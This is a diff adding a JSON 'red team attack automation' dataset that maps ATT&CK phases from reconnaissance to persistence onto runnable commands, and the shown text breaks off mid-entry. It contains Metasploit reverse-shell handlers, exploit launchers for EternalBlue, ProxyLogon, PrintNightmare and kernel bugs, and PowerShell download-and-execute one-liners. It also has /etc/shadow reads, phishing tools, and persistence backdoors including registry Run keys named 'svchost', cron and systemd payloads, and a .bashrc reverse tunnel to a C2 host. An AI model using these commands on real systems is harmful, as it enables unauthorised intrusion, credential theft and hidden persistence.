@@ -1,0 +1,1677 @@
+{
+  "metadata": {
+    "name": "Comprehensive Red Team Attack Automation Dataset",
+    "version": "3.1",
+    "generated": "2026-03-10T15:30:00Z",
+    "description": "Complete dataset covering all attack phases with multiple techniques and tool integrations",
+    "attack_phases": [
+      "Reconnaissance",
+      "Scanning & Enumeration",
+      "Exploitation",
+      "Privilege Escalation",
+      "Persistence",
+      "Lateral Movement",
+      "Defense Evasion",
+      "Exfiltration"
+    ],
+    "total_scenarios": 250,
+    "integrated_tools": 75,
+    "techniques_per_scenario": "3-8 alternatives"
+  },
+  "attack_scenarios": [
+    {
+      "scenario_id": "RECON-001",
+      "phase": "Reconnaissance",
+      "tactic_id": "TA0043",
+      "tactic_name": "Reconnaissance",
+      "technique_id": "T1590",
+      "technique_name": "Gather Victim Network Information",
+      "description": "Discover target network infrastructure, domains, and IP ranges using multiple OSINT sources",
+      "objective": "Comprehensive target discovery with 100% coverage using multiple sources",
+      "success_criteria": "Identify at least 80% of target's public-facing assets",
+      "tools_and_methods": {
+        "primary": [
+          {
+            "tool": "theHarvester",
+            "command": "theHarvester -d {target_domain} -b all -f harvester_results.json",
+            "description": "Email, subdomain, and employee harvesting from public sources",
+            "data_sources": ["google", "bing", "linkedin", "twitter", "github", "pgp"]
+          },
+          {
+            "tool": "Amass",
+            "command": "amass enum -d {target_domain} -o amass_results.txt -config config.ini",
+            "description": "Deep subdomain enumeration with multiple techniques",
+            "data_sources": ["certificates", "search_engines", "dns", "scraping"]
+          },
+          {
+            "tool": "Shodan",
+            "command": "shodan search 'org:\"{target_org}\"' --fields ip_str,port,hostnames --separator , > shodan_results.csv",
+            "description": "Internet-facing device discovery",
+            "api_key_required": true
+          }
+        ],
+        "alternatives": [
+          {
+            "tool": "dnsrecon",
+            "command": "dnsrecon -d {target_domain} -t axfr,brt,bing,goo,srv -D subdomains.txt",
+            "description": "DNS enumeration with zone transfer attempts"
+          },
+          {
+            "tool": "Sublist3r",
+            "command": "sublist3r -d {target_domain} -o subdomains.txt",
+            "description": "Fast subdomain enumeration using search engines"
+          },
+          {
+            "tool": "Censys",
+            "command": "censys search 'parsed.names: {target_domain}' --format json > censys_results.json",
+            "description": "Certificate transparency and host data"
+          }
+        ],
+        "osint_sources": [
+          "Wayback Machine: https://archive.org/wayback/available?url={target_domain}",
+          "Certificate Transparency: https://crt.sh/?q=%25.{target_domain}",
+          "DNS Dumpster: https://dnsdumpster.com/",
+          "VirusTotal: https://www.virustotal.com/api/v3/domains/{target_domain}"
+        ],
+        "automation_scripts": {
+          "python": "import subprocess\nimport json\nfrom concurrent.futures import ThreadPoolExecutor\n\ndef run_osint_tools(domain):\n    results = {}\n    tools = [\n        ('theHarvester', f'theHarvester -d {domain} -b all -f harvester.json'),\n        ('amass', f'amass enum -d {domain} -o amass.txt'),\n        ('dnsrecon', f'dnsrecon -d {domain} -t std')\n    ]\n    \n    with ThreadPoolExecutor(max_workers=3) as executor:\n        futures = {executor.submit(subprocess.run, cmd, shell=True, capture_output=True): name \n                  for name, cmd in tools}\n    \n    return results"
+        }
+      },
+      "failure_recovery": {
+        "retry_strategy": "exponential_backoff",
+        "max_retries": 3,
+        "fallback_tools": ["dnsrecon", "sublist3r", "knockpy"],
+        "data_correlation": "Cross-reference results from multiple sources",
+        "partial_results_handling": "Save whatever data is found and continue"
+      }
+    },
+    {
+      "scenario_id": "RECON-002",
+      "phase": "Reconnaissance",
+      "tactic_id": "TA0043",
+      "tactic_name": "Reconnaissance",
+      "technique_id": "T1595",
+      "technique_name": "Active Scanning",
+      "description": "Active port scanning and service detection with multiple tool options",
+      "objective": "Complete port mapping and service identification",
+      "success_criteria": "Map all open ports and accurately identify 90% of services",
+      "tools_and_methods": {
+        "primary": [
+          {
+            "tool": "nmap",
+            "commands": [
+              "nmap -sS -sV -p- -T4 --min-rate=1000 {target} -oA full_scan",
+              "nmap -sC -sV -p $(grep open full_scan.gnmap | cut -d' ' -f2 | tr '\\n' ',') {target} -oA service_scan",
+              "nmap --script vuln -p $(grep open full_scan.gnmap | cut -d' ' -f2 | tr '\\n' ',') {target} -oA vuln_scan"
+            ]
+          },
+          {
+            "tool": "masscan",
+            "command": "masscan -p1-65535 --rate=10000 --output-format json -oJ masscan.json {target}"
+          }
+        ],
+        "alternatives": [
+          {
+            "tool": "rustscan",
+            "command": "rustscan -a {target} --range 1-65535 -- -sV -sC"
+          },
+          {
+            "tool": "naabu",
+            "command": "naabu -host {target} -p 1-65535 -o naabu.txt"
+          },
+          {
+            "tool": "unicornscan",
+            "command": "unicornscan -mT -p 1-65535 {target}"
+          }
+        ],
+        "fingerprinting": {
+          "os_detection": ["nmap -O {target}", "p0f -i eth0"],
+          "service_detection": ["whatweb -v {target}", "wappalyzer"],
+          "banner_grabbing": ["nc -nv {target} 80", "curl -I {target}:80"]
+        }
+      },
+      "failure_recovery": {
+        "retry_strategy": "exponential_backoff",
+        "max_retries": 3,
+        "fallback_tools": ["masscan", "unicornscan"],
+        "partial_results_handling": "Save open ports even if service detection fails"
+      }
+    },
+    {
+      "scenario_id": "RECON-003",
+      "phase": "Reconnaissance",
+      "tactic_id": "TA0043",
+      "tactic_name": "Reconnaissance",
+      "technique_id": "T1592",
+      "technique_name": "Gather Victim Host Information",
+      "description": "Collect information about target hosts including OS, services, and configurations",
+      "objective": "Build detailed profile of target hosts",
+      "success_criteria": "Identify OS and key services for 70% of discovered hosts",
+      "tools_and_methods": {
+        "primary": [
+          {
+            "tool": "nmap",
+            "command": "nmap -O -sV --osscan-guess {target} -oA os_detection",
+            "description": "OS and service detection with aggressive guessing"
+          },
+          {
+            "tool": "p0f",
+            "command": "p0f -i {interface} -o p0f.log",
+            "description": "Passive OS fingerprinting from network traffic"
+          }
+        ],
+        "alternatives": [
+          {
+            "tool": "xprobe2",
+            "command": "xprobe2 -v {target}",
+            "description": "Active OS fingerprinting"
+          },
+          {
+            "tool": "whatweb",
+            "command": "whatweb -v {target} --log-json=whatweb.json",
+            "description": "Web technology identification"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "linear_backoff",
+        "max_retries": 2,
+        "fallback_tools": ["whatweb", "wappalyzer-cli"]
+      }
+    },
+    {
+      "scenario_id": "RECON-004",
+      "phase": "Reconnaissance",
+      "tactic_id": "TA0043",
+      "tactic_name": "Reconnaissance",
+      "technique_id": "T1598",
+      "technique_name": "Phishing for Information",
+      "description": "Gather information through social engineering and phishing techniques",
+      "objective": "Collect credentials or sensitive information via phishing",
+      "success_criteria": "Successfully harvest credentials or gather intelligence",
+      "tools_and_methods": {
+        "primary": [
+          {
+            "tool": "gophish",
+            "command": "./gophish",
+            "description": "Open-source phishing framework",
+            "setup_required": true
+          },
+          {
+            "tool": "setoolkit",
+            "command": "setoolkit",
+            "description": "Social Engineering Toolkit",
+            "interactive": true
+          }
+        ],
+        "alternatives": [
+          {
+            "tool": "phishery",
+            "command": "phishery -u {target_url} -c phishery.conf",
+            "description": "Word-based phishing tool"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "manual_intervention",
+        "max_retries": 1,
+        "notes": "Phishing requires careful setup and social engineering"
+      }
+    },
+    {
+      "scenario_id": "SCAN-001",
+      "phase": "Scanning & Enumeration",
+      "tactic_id": "TA0043",
+      "tactic_name": "Reconnaissance",
+      "technique_id": "T1046",
+      "technique_name": "Network Service Scanning",
+      "description": "Identify open ports and running services on target systems",
+      "objective": "Complete port mapping and service identification",
+      "success_criteria": "Identify all open ports on target systems",
+      "tools_and_methods": {
+        "primary": [
+          {
+            "tool": "nmap",
+            "commands": [
+              "nmap -sS -p- -T4 --min-rate=1000 {target} -oA full_port_scan",
+              "nmap -sV -p $(grep open full_port_scan.gnmap | cut -d' ' -f2 | tr '\\n' ',') {target} -oA service_scan"
+            ]
+          }
+        ],
+        "alternatives": [
+          {
+            "tool": "masscan",
+            "command": "masscan -p1-65535 --rate=10000 -oJ masscan.json {target}"
+          },
+          {
+            "tool": "rustscan",
+            "command": "rustscan -a {target} --range 1-65535 -- -sV"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "exponential_backoff",
+        "max_retries": 3,
+        "fallback_tools": ["masscan", "unicornscan"]
+      }
+    },
+    {
+      "scenario_id": "SCAN-002",
+      "phase": "Scanning & Enumeration",
+      "tactic_id": "TA0043",
+      "tactic_name": "Reconnaissance",
+      "technique_id": "T1040",
+      "technique_name": "Network Sniffing",
+      "description": "Capture network traffic to discover hosts and services passively",
+      "objective": "Passive network discovery without active scanning",
+      "success_criteria": "Identify live hosts and services from captured traffic",
+      "tools_and_methods": {
+        "primary": [
+          {
+            "tool": "tcpdump",
+            "command": "tcpdump -i {interface} -w capture.pcap -c 10000",
+            "description": "Capture network traffic"
+          },
+          {
+            "tool": "tshark",
+            "command": "tshark -i {interface} -Y 'tcp.flags.syn==1' -T fields -e ip.src -e tcp.srcport",
+            "description": "Extract SYN packets to identify services"
+          }
+        ],
+        "alternatives": [
+          {
+            "tool": "wireshark",
+            "command": "wireshark -i {interface} -k",
+            "description": "GUI-based packet capture"
+          },
+          {
+            "tool": "netsniff-ng",
+            "command": "netsniff-ng --in {interface} --out capture.pcap --silent --bind-cpu 0",
+            "description": "High-performance packet capture"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "interface_check",
+        "max_retries": 2,
+        "fallback_tools": ["tcpdump", "ngrep"]
+      }
+    },
+    {
+      "scenario_id": "ENUM-001",
+      "phase": "Scanning & Enumeration",
+      "tactic_id": "TA0007",
+      "tactic_name": "Discovery",
+      "technique_id": "T1087",
+      "technique_name": "Account Discovery",
+      "description": "Enumerate users, groups, and permissions across multiple platforms",
+      "objective": "Compile complete list of users and privileges",
+      "success_criteria": "Identify all local and domain users",
+      "tools_and_methods": {
+        "windows_methods": [
+          {
+            "tool": "net.exe",
+            "commands": [
+              "net user /domain",
+              "net group /domain",
+              "net localgroup administrators"
+            ]
+          },
+          {
+            "tool": "PowerShell",
+            "commands": [
+              "Get-ADUser -Filter * -Properties *",
+              "Get-ADGroupMember 'Domain Admins'",
+              "Get-LocalUser",
+              "Get-WmiObject -Class Win32_UserAccount"
+            ]
+          },
+          {
+            "tool": "BloodHound",
+            "command": "SharpHound.exe --CollectionMethods All --Domain {domain} --OutputDirectory ./"
+          },
+          {
+            "tool": "CrackMapExec",
+            "command": "crackmapexec smb {target} -u '' -p '' --users"
+          }
+        ],
+        "linux_methods": [
+          {
+            "tool": "native_commands",
+            "commands": [
+              "cat /etc/passwd",
+              "cat /etc/shadow",
+              "getent passwd",
+              "getent group",
+              "id",
+              "w",
+              "who",
+              "last"
+            ]
+          },
+          {
+            "tool": "enum4linux",
+            "command": "enum4linux -a {target}"
+          },
+          {
+            "tool": "rpcclient",
+            "command": "rpcclient -U '' -N {target} -c 'enumdomusers'"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "alternative_approach",
+        "max_retries": 3,
+        "fallback_methods": ["ldapsearch", "wmic"]
+      }
+    },
+    {
+      "scenario_id": "ENUM-002",
+      "phase": "Scanning & Enumeration",
+      "tactic_id": "TA0007",
+      "tactic_name": "Discovery",
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "description": "Gather detailed system information from compromised hosts",
+      "objective": "Collect OS version, patches, installed software, and security tools",
+      "success_criteria": "Complete system profile including OS, patches, and software",
+      "tools_and_methods": {
+        "windows_commands": [
+          {
+            "tool": "systeminfo",
+            "command": "systeminfo"
+          },
+          {
+            "tool": "wmic",
+            "commands": [
+              "wmic os get Caption,Version,CSDVersion",
+              "wmic qfe list",
+              "wmic product get name,version"
+            ]
+          },
+          {
+            "tool": "powershell",
+            "commands": [
+              "Get-ComputerInfo",
+              "Get-WmiObject Win32_OperatingSystem",
+              "Get-Process | Select ProcessName,Id"
+            ]
+          }
+        ],
+        "linux_commands": [
+          {
+            "tool": "uname",
+            "command": "uname -a"
+          },
+          {
+            "tool": "lsb_release",
+            "command": "lsb_release -a"
+          },
+          {
+            "tool": "hostnamectl",
+            "command": "hostnamectl"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "permission_check",
+        "max_retries": 2,
+        "fallback_methods": ["manual enumeration", "privilege escalation first"]
+      }
+    },
+    {
+      "scenario_id": "ENUM-003",
+      "phase": "Scanning & Enumeration",
+      "tactic_id": "TA0007",
+      "tactic_name": "Discovery",
+      "technique_id": "T1135",
+      "technique_name": "Network Share Discovery",
+      "description": "Find network shares accessible on remote systems",
+      "objective": "Identify accessible SMB/NFS shares for lateral movement",
+      "success_criteria": "List all accessible shares",
+      "tools_and_methods": {
+        "primary": [
+          {
+            "tool": "smbclient",
+            "command": "smbclient -L //{target} -N"
+          },
+          {
+            "tool": "net",
+            "command": "net view \\\\{target}"
+          },
+          {
+            "tool": "enum4linux",
+            "command": "enum4linux -S {target}"
+          }
+        ],
+        "alternatives": [
+          {
+            "tool": "crackmapexec",
+            "command": "crackmapexec smb {target} --shares"
+          },
+          {
+            "tool": "smbmap",
+            "command": "smbmap -H {target}"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "credential_try",
+        "max_retries": 3,
+        "notes": "Try null session first, then with discovered credentials"
+      }
+    },
+    {
+      "scenario_id": "ENUM-004",
+      "phase": "Scanning & Enumeration",
+      "tactic_id": "TA0007",
+      "tactic_name": "Discovery",
+      "technique_id": "T1049",
+      "technique_name": "System Network Connections Discovery",
+      "description": "Discover network connections and open ports on local system",
+      "objective": "Map network connections for pivoting opportunities",
+      "success_criteria": "Identify all active connections and listening ports",
+      "tools_and_methods": {
+        "windows_commands": [
+          {
+            "tool": "netstat",
+            "commands": [
+              "netstat -ano",
+              "netstat -rn"
+            ]
+          },
+          {
+            "tool": "powershell",
+            "command": "Get-NetTCPConnection | Where-Object {$_.State -eq 'Listen'}"
+          }
+        ],
+        "linux_commands": [
+          {
+            "tool": "netstat",
+            "commands": [
+              "netstat -tulpn",
+              "ss -tulpn"
+            ]
+          },
+          {
+            "tool": "lsof",
+            "command": "lsof -i"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "privilege_check",
+        "max_retries": 2,
+        "notes": "Some connections may require root/admin privileges"
+      }
+    },
+    {
+      "scenario_id": "EXPLOIT-001",
+      "phase": "Exploitation",
+      "tactic_id": "TA0002",
+      "tactic_name": "Execution",
+      "technique_id": "T1203",
+      "technique_name": "Exploitation for Client Execution",
+      "description": "Multiple exploitation techniques with automatic version matching",
+      "objective": "Gain initial access through any available vulnerability",
+      "success_criteria": "Achieve code execution on target",
+      "tools_and_methods": {
+        "automatic_exploiters": [
+          {
+            "tool": "Metasploit",
+            "commands": [
+              "msfconsole -q -x 'use exploit/multi/handler; set PAYLOAD windows/meterpreter/reverse_tcp; set LHOST {lhost}; set LPORT {lport}; exploit -j'",
+              "msfconsole -q -x 'use exploit/multi/ssh/sshexec; set RHOSTS {target}; set USERNAME {user}; set PASSWORD {pass}; exploit'"
+            ],
+            "resource_scripts": {
+              "auto_exploit": "use auxiliary/scanner/portscan/tcp\nset RHOSTS {target}\nrun\nhosts -R\nuse exploit/multi/handler\nset PAYLOAD {payload}\nset LHOST {lhost}\nset LPORT {lport}\nexploit -j"
+            }
+          },
+          {
+            "tool": "Searchsploit",
+            "command": "searchsploit {service} {version} -w -t",
+            "description": "Find exploits for specific services"
+          }
+        ],
+        "exploit_chaining": {
+          "strategy": "Try all matching exploits in order of success probability",
+          "fallback": "If exploit fails, try next best match",
+          "custom_exploits": [
+            {
+              "name": "EternalBlue",
+              "condition": "port 445 open AND os == 'Windows 7/2008'",
+              "command": "python eternalblue_exploit.py {target} {lhost}"
+            },
+            {
+              "name": "ProxyLogon",
+              "condition": "port 443 open AND service == 'Microsoft Exchange'",
+              "command": "python proxylogon.py -t {target} -u user@domain.com"
+            },
+            {
+              "name": "PrintNightmare",
+              "condition": "port 445 open AND os == 'Windows'",
+              "command": "python CVE-2021-1675.py {target} {user}:{pass}"
+            }
+          ]
+        }
+      },
+      "failure_recovery": {
+        "retry_strategy": "version_matching",
+        "max_retries": 5,
+        "fallback_methods": ["manual exploit selection", "try different payloads"]
+      }
+    },
+    {
+      "scenario_id": "EXPLOIT-002",
+      "phase": "Exploitation",
+      "tactic_id": "TA0002",
+      "tactic_name": "Execution",
+      "technique_id": "T1059",
+      "technique_name": "Command and Scripting Interpreter",
+      "description": "Execute commands and scripts on target systems",
+      "objective": "Run arbitrary commands on compromised systems",
+      "success_criteria": "Execute command and receive output",
+      "tools_and_methods": {
+        "windows_execution": [
+          {
+            "tool": "cmd",
+            "command": "cmd.exe /c {command}"
+          },
+          {
+            "tool": "powershell",
+            "commands": [
+              "powershell -Command {command}",
+              "powershell -EncodedCommand {encoded_command}"
+            ]
+          },
+          {
+            "tool": "wmic",
+            "command": "wmic process call create \"{command}\""
+          }
+        ],
+        "linux_execution": [
+          {
+            "tool": "bash",
+            "command": "bash -c '{command}'"
+          },
+          {
+            "tool": "python",
+            "command": "python -c '{command}'"
+          },
+          {
+            "tool": "perl",
+            "command": "perl -e '{command}'"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "alternative_interpreter",
+        "max_retries": 3,
+        "fallback_methods": ["try different shells", "encoded commands"]
+      }
+    },
+    {
+      "scenario_id": "EXPLOIT-003",
+      "phase": "Exploitation",
+      "tactic_id": "TA0002",
+      "tactic_name": "Execution",
+      "technique_id": "T1106",
+      "technique_name": "Native API",
+      "description": "Use native API calls for execution",
+      "objective": "Execute code through Windows API calls",
+      "success_criteria": "Successfully call Windows API",
+      "tools_and_methods": {
+        "primary": [
+          {
+            "tool": "WinAPI",
+            "commands": [
+              "CreateProcess",
+              "ShellExecute",
+              "WinExec"
+            ]
+          }
+        ],
+        "alternatives": [
+          {
+            "tool": "PowerShell",
+            "command": "[System.Diagnostics.Process]::Start('{command}')"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "fallback_to_other_apis",
+        "max_retries": 3
+      }
+    },
+    {
+      "scenario_id": "PRIVESC-001",
+      "phase": "Privilege Escalation",
+      "tactic_id": "TA0004",
+      "tactic_name": "Privilege Escalation",
+      "technique_id": "T1068",
+      "technique_name": "Exploitation for Privilege Escalation",
+      "description": "Comprehensive privilege escalation using all known techniques",
+      "objective": "Achieve SYSTEM/root access through any vector",
+      "success_criteria": "Obtain highest privileges on system",
+      "windows_privesc": {
+        "enumeration_tools": [
+          {
+            "tool": "WinPEAS",
+            "command": "winpeas.exe > peas_output.txt",
+            "download": "https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASany.exe"
+          },
+          {
+            "tool": "PowerUp",
+            "command": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Privesc/PowerUp.ps1'); Invoke-AllChecks\""
+          },
+          {
+            "tool": "SharpUp",
+            "command": "SharpUp.exe audit"
+          },
+          {
+            "tool": "Seatbelt",
+            "command": "Seatbelt.exe -group=all"
+          }
+        ],
+        "exploit_techniques": [
+          {
+            "name": "Token Impersonation",
+            "tools": ["Incognito", "RottenPotato", "JuicyPotato", "SweetPotato"],
+            "commands": [
+              "incognito.exe list_tokens -u",
+              "incognito.exe execute -c \"NT AUTHORITY\\SYSTEM\" cmd.exe",
+              "JuicyPotato.exe -t * -p cmd.exe -a \"/c whoami\"",
+              "SweetPotato.exe -p cmd.exe -a \"/c whoami\""
+            ]
+          },
+          {
+            "name": "UAC Bypass",
+            "tools": ["UACMe", "CMSTP", "Fodhelper", "EventVwr"],
+            "commands": [
+              "UACMe.exe 59 cmd.exe",
+              "powershell -c Start-Process cmd -Verb runAs",
+              "cmstp.exe /s /ns cmstp.inf",
+              "fodhelper.exe"
+            ]
+          },
+          {
+            "name": "Service Exploitation",
+            "tools": ["sc", "PowerUp", "Get-ServiceUnquoted", "AccessChk"],
+            "commands": [
+              "sc qc {service_name}",
+              "Get-WmiObject win32_service | select Name, State, PathName",
+              "powershell -c \"IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Privesc/Get-ServiceUnquoted.ps1'); Get-ServiceUnquoted\"",
+              "accesschk.exe -uwcqv \"Authenticated Users\" *"
+            ]
+          },
+          {
+            "name": "Kernel Exploits",
+            "tools": ["Watson", "Sherlock", "Windows-Exploit-Suggester", "Precompiled-Kernel-Exploits"],
+            "commands": [
+              "python windows-exploit-suggester.py --database {update_file} --systeminfo systeminfo.txt",
+              "Watson.exe",
+              "powershell -c \"IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/rasta-mouse/Sherlock/master/Sherlock.ps1'); Find-AllVulns\""
+            ]
+          },
+          {
+            "name": "AlwaysInstallElevated",
+            "tools": ["reg", "msiexec"],
+            "commands": [
+              "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+              "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated",
+              "msiexec /q /i {payload.msi}"
+            ]
+          }
+        ]
+      },
+      "linux_privesc": {
+        "enumeration_tools": [
+          {
+            "tool": "LinPEAS",
+            "command": "./linpeas.sh -a > linpeas.txt",
+            "download": "https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh"
+          },
+          {
+            "tool": "LinEnum",
+            "command": "./LinEnum.sh -s -t -r report -e /tmp/",
+            "download": "https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh"
+          },
+          {
+            "tool": "linux-smart-enumeration",
+            "command": "./lse.sh -l 2 -i",
+            "download": "https://github.com/diego-treitos/linux-smart-enumeration/releases/latest/download/lse.sh"
+          }
+        ],
+        "exploit_techniques": [
+          {
+            "name": "SUID Exploitation",
+            "command": "find / -perm -4000 -type f 2>/dev/null",
+            "exploit_db": "https://gtfobins.github.io/"
+          },
+          {
+            "name": "Sudo Exploitation",
+            "command": "sudo -l",
+            "exploit_db": "https://gtfobins.github.io/"
+          },
+          {
+            "name": "Kernel Exploits",
+            "tools": ["linux-exploit-suggester", "dirtycow", "pwnkit", "DirtyPipe"],
+            "commands": [
+              "perl linux-exploit-suggester-2.pl",
+              "./dirtycow /etc/passwd",
+              "python3 pwnkit.py",
+              "python3 dirtypipe.py"
+            ]
+          },
+          {
+            "name": "Capabilities Exploitation",
+            "command": "getcap -r / 2>/dev/null"
+          },
+          {
+            "name": "Cron Job Exploitation",
+            "commands": [
+              "cat /etc/crontab",
+              "cat /etc/cron.d/*",
+              "cat /var/spool/cron/crontabs/* 2>/dev/null"
+            ]
+          },
+          {
+            "name": "PATH Hijacking",
+            "command": "echo $PATH",
+            "exploit": "Create executable in writable PATH directory"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "exhaustive",
+        "max_retries": 10,
+        "notes": "Try all techniques sequentially until success"
+      }
+    },
+    {
+      "scenario_id": "PRIVESC-002",
+      "phase": "Privilege Escalation",
+      "tactic_id": "TA0004",
+      "tactic_name": "Privilege Escalation",
+      "technique_id": "T1548",
+      "technique_name": "Abuse Elevation Control Mechanism",
+      "description": "Bypass or abuse elevation controls like UAC, sudo, etc.",
+      "objective": "Execute with elevated privileges",
+      "success_criteria": "Run commands with higher privileges",
+      "tools_and_methods": {
+        "windows": [
+          {
+            "name": "UAC Bypass via CMSTP",
+            "command": "cmstp.exe /s /ns cmstp.inf"
+          },
+          {
+            "name": "UAC Bypass via Fodhelper",
+            "command": "fodhelper.exe"
+          },
+          {
+            "name": "UAC Bypass via ComputerDefaults",
+            "command": "computerdefaults.exe"
+          }
+        ],
+        "linux": [
+          {
+            "name": "Sudo Token Abuse",
+            "command": "sudo -k && sudo -v && sudo {command}"
+          },
+          {
+            "name": "Polkit Exploitation",
+            "command": "pkexec {command}"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "try_different_bypasses",
+        "max_retries": 5
+      }
+    },
+    {
+      "scenario_id": "PRIVESC-003",
+      "phase": "Privilege Escalation",
+      "tactic_id": "TA0004",
+      "tactic_name": "Privilege Escalation",
+      "technique_id": "T1547",
+      "technique_name": "Boot or Logon Autostart Execution",
+      "description": "Use autostart mechanisms to escalate privileges",
+      "objective": "Gain elevated privileges via startup scripts",
+      "success_criteria": "Execute payload at startup with high privileges",
+      "tools_and_methods": {
+        "windows": [
+          {
+            "name": "Registry Run Keys",
+            "commands": [
+              "reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v {name} /t REG_SZ /d {payload}",
+              "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v {name} /t REG_SZ /d {payload}"
+            ]
+          },
+          {
+            "name": "Startup Folder",
+            "commands": [
+              "copy {payload} \"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\\"",
+              "copy {payload} \"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\\""
+            ]
+          }
+        ],
+        "linux": [
+          {
+            "name": "Cron Jobs",
+            "commands": [
+              "echo '@reboot root {payload}' >> /etc/crontab",
+              "echo '* * * * * root {payload}' > /etc/cron.d/{jobname}"
+            ]
+          },
+          {
+            "name": "Systemd Services",
+            "command": "cp {service_file} /etc/systemd/system/ && systemctl enable {service}"
+          }
+        ]
+      },
+      "failure_recovery": {
+        "retry_strategy": "multiple_locations",
+        "max_retries": 4
+      }
+    },
+    {
+      "scenario_id": "PERSIST-001",
+      "phase": "Persistence",
+      "tactic_id": "TA0003",
+      "tactic_name": "Persistence",
+      "technique_id": "T1505",
+      "technique_name": "Server Software Component",
+      "description": "Establish persistent access through multiple mechanisms",
+      "objective": "Maintain access across reboots and credential changes",
+      "success_criteria": "Access restored after reboot",
+      "windows_persistence": {
+        "registry_methods": [
+          {
+            "location": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+            "command": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v updater /t REG_SZ /d \"{payload_path}\""
+          },
+          {
+            "location": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+            "command": "reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v svchost /t REG_SZ /d \"{payload_path}\""
+          },
+          {
+            "location": "HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Userinit",
+            "command": "reg add HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon /v Userinit /t REG_SZ /d \"C:\\Windows\\system32\\userinit.exe,{payload_path}\""
+          },
+          {
+            "location": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce",
+            "command": "reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v updater /t REG_SZ /d \"{payload_path}\""
+          }
+        ],
+        "service_methods": [
+          {
+            "tool": "sc.exe",
+            "command": "sc create {service_name} binPath= \"{payload_path}\" start= auto",
+            "verification": "sc query {service_name}"
+          },
+          {
+            "tool": "PowerShell",
+            "command": "New-Service -Name {service_name} -BinaryPathName {payload_path} -StartupType Automatic"
+          }
+        ],
+        "scheduled_tasks": [
+          {
+            "tool": "schtasks",
+            "command": "schtasks /create /tn {task_name} /tr {payload_path} /sc daily /st 09:00",
+            "alternatives": [
+              "schtasks /create /tn {task_name} /tr {payload_path} /sc onlogon",
+              "schtasks /create /tn {task_name} /tr {payload_path} /sc onidle",
+              "schtasks /create /tn {task_name} /tr {payload_path} /sc ONEVENT /EC System /MO *[System/EventID=1]"
+            ]
+          }
+        ],
+        "startup_folder": {
+          "current_user": "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\{payload_name}",
+          "all_users": "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\{payload_name}"
+        },
+        "wmi_persistence": {
+          "tool": "powershell",
+          "command": "Register-WmiEvent -Query \"SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName='explorer.exe'\" -Action {action}"
+        }
+      },
+      "linux_persistence": {
+        "cron_methods": [
+          {
+            "location": "/etc/crontab",
+            "command": "echo \"@reboot root {payload_path}\" >> /etc/crontab"
+          },
+          {
+            "location": "/etc/cron.d/",
+            "command": "echo \"* * * * * root {payload_path}\" > /etc/cron.d/{job_name}"
+          },
+          {
+            "user_crontab": "crontab -e",
+            "command": "(crontab -l 2>/dev/null; echo \"@reboot {payload_path}\") | crontab -"
+          }
+        ],
+        "service_methods": [
+          {
+            "tool": "systemd",
+            "command": "cat > /etc/systemd/system/{service_name}.service << EOF\n[Unit]\nDescription={service_name}\nAfter=network.target\n\n[Service]\nExecStart={payload_path}\nRestart=always\nRestartSec=10\n\n[Install]\nWantedBy=multi-user.target\nEOF\nsystemctl enable {service_name}\nsystemctl start {service_name}"
+          },
+          {
+            "tool": "init.d",
+            "command": "cp {script} /etc/init.d/{service_name} && update-rc.d {service_name} defaults"
+          }
+        ],
+        "ssh_methods": [
+          {
+            "description": "Add authorized key",
+            "command": "echo \"{public_key}\" >> ~/.ssh/authorized_keys"
+          },
+          {
+            "description": "SSH wrapper backdoor",
+            "command": "echo 'ssh -R 1080 {c2}:{port}' >> ~/.bashrc"
+          },
+          {
+            "description": "SSH config persistence",
+            "command": "echo 'PermitUserEnvironment yes' >> /etc/ssh/sshd_config && service ssh restart"
+          }
+        ],
+        "bashrc_methods": [
+          {
+            "location": "~/.bashrc",
+            "command": "echo '{payload_command}' >> ~/.bashrc"
+          },
+          {
+            "location": "/etc/profile",
+            "command": "echo '{payload_command}' >> /etc/profile"
+          },
+          {
+            "location": "~/.bash_profile",
+            "command": "echo '{payload_command}' >> ~/.bash_profile"
+          }
+        ],
+        "ld_preload": {
